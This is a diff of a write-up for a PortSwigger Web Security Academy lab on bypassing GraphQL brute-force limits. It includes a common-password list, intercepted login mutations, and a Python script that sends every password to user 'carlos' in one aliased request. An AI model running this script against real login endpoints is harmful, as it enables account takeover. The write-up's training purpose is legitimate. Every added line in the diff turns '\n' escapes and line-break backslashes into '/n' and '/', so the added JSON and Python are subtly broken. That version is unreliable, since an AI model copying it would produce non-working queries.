@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   GraphQL Anti-Brute-Force Protection Bypass notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: diagram-project
@@ -35,7 +35,7 @@ Purpose: **gravate login** to connect as **carlos**, using the password list pro
 
 ```json
 {
-  "query": "\nquery getBlogSummaries {\n    getAllBlogPosts {\n        image\n        title\n        summary\n        id\n    }\n}",
+  "query": "/nquery getBlogSummaries {/n    getAllBlogPosts {/n        image/n        title/n        summary/n        id/n    }/n}",
   "operationName": "getBlogSummaries"
 }
 ```
@@ -46,7 +46,7 @@ By intercepting the connection, we recover a mutation of the type:
 
 ```json
 {
-  "query": "\n    mutation login($input: LoginInput!) {\n        login(input: $input) {\n            token\n            success\n        }\n    }",
+  "query": "/n    mutation login($input: LoginInput!) {/n        login(input: $input) {/n            token/n            success/n        }/n    }",
   "operationName": "login",
   "variables": {
     "input": {
@@ -94,105 +94,105 @@ A natural idea is to send several `login` calls in **a single mutation**.
 
 <summary><a href="https://portswigger.net/web-security/authentication/auth-lab-passwords">Authentication lab passwords</a></summary>
 
-123456\
-password\
-12345678\
-qwerty\
-123456789\
-12345\
-1234\
-111111\
-1234567\
-dragon\
-123123\
-baseball\
-abc123\
-football\
-monkey\
-letmein\
-shadow\
-master\
-666666\
-qwertyuiop\
-123321\
-mustang\
-1234567890\
-michael\
-654321\
-superman\
-1qaz2wsx\
-7777777\
-121212\
-000000\
-qazwsx\
-123qwe\
-killer\
-trustno1\
-jordan\
-jennifer\
-zxcvbnm\
-asdfgh\
-hunter\
-buster\
-soccer\
-harley\
-batman\
-andrew\
-tigger\
-sunshine\
-iloveyou\
-2000\
-charlie\
-robert\
-thomas\
-hockey\
-ranger\
-daniel\
-starwars\
-klaster\
-112233\
-george\
-computer\
-michelle\
-jessica\
-pepper\
-1111\
-zxcvbn\
-555555\
-11111111\
-131313\
-freedom\
-777777\
-pass\
-maggie\
-159753\
-aaaaaa\
-ginger\
-princess\
-joshua\
-cheese\
-amanda\
-summer\
-love\
-ashley\
-nicole\
-chelsea\
-biteme\
-matthew\
-access\
-yankees\
-987654321\
-dallas\
-austin\
-thunder\
-taylor\
-matrix\
-mobilemail\
-mom\
-monitor\
-monitoring\
-montana\
-moon\
+123456/
+password/
+12345678/
+qwerty/
+123456789/
+12345/
+1234/
+111111/
+1234567/
+dragon/
+123123/
+baseball/
+abc123/
+football/
+monkey/
+letmein/
+shadow/
+master/
+666666/
+qwertyuiop/
+123321/
+mustang/
+1234567890/
+michael/
+654321/
+superman/
+1qaz2wsx/
+7777777/
+121212/
+000000/
+qazwsx/
+123qwe/
+killer/
+trustno1/
+jordan/
+jennifer/
+zxcvbnm/
+asdfgh/
+hunter/
+buster/
+soccer/
+harley/
+batman/
+andrew/
+tigger/
+sunshine/
+iloveyou/
+2000/
+charlie/
+robert/
+thomas/
+hockey/
+ranger/
+daniel/
+starwars/
+klaster/
+112233/
+george/
+computer/
+michelle/
+jessica/
+pepper/
+1111/
+zxcvbn/
+555555/
+11111111/
+131313/
+freedom/
+777777/
+pass/
+maggie/
+159753/
+aaaaaa/
+ginger/
+princess/
+joshua/
+cheese/
+amanda/
+summer/
+love/
+ashley/
+nicole/
+chelsea/
+biteme/
+matthew/
+access/
+yankees/
+987654321/
+dallas/
+austin/
+thunder/
+taylor/
+matrix/
+mobilemail/
+mom/
+monitor/
+monitoring/
+montana/
+moon/
 moscow
 
 </details>
@@ -239,7 +239,7 @@ mutation{
 
 ### 3) Contouring: Using Aliases
 
-GraphQL makes it possible to rename each call using **aliases**. \
+GraphQL makes it possible to rename each call using **aliases**. /
 Thus, you can execute **several login attempts in a single HTTP request**, which reduces the impact of the limit rate
 
 Valid example:
@@ -290,9 +290,9 @@ passwords = ["123456", "password", "12345678", "qwerty", "123456789", "12345", "
 def brute_force_all_at_once():
     print("[*] Creating GraphQL query with all passwords...")
 
-    query = "mutation login {\n"
+    query = "mutation login {/n"
     for i, pwd in enumerate(passwords):
-        query += f'  login{i}: login(input: {{ username: "carlos", password: "{pwd}" }}) {{\n    token\n    success\n  }}\n'
+        query += f'  login{i}: login(input: {{ username: "carlos", password: "{pwd}" }}) {{/n    token/n    success/n  }}/n'
     query += "}"
 
     print(f"[*] Query length: {len(query)} characters")
@@ -311,7 +311,7 @@ def brute_force_all_at_once():
             for i, pwd in enumerate(passwords):
                 result = data.get("data", {}).get(f"login{i}")
                 if result and result.get("success"):
-                    print(f"\n[+] SUCCESS!")
+                    print(f"/n[+] SUCCESS!")
                     print(f"[+] Username: carlos")
                     print(f"[+] Password: {pwd}")
                     print(f"[+] Token: {result.get('token')}")
@@ -335,9 +335,9 @@ if __name__ == "__main__":
     print("=" * 50)
 
     if brute_force_all_at_once():
-        print("\n[+] Attack completed successfully!")
+        print("/n[+] Attack completed successfully!")
     else:
-        print("\n[-] Attack failed")
+        print("/n[-] Attack failed")
 ```
 
 The password found for **carlos** is:
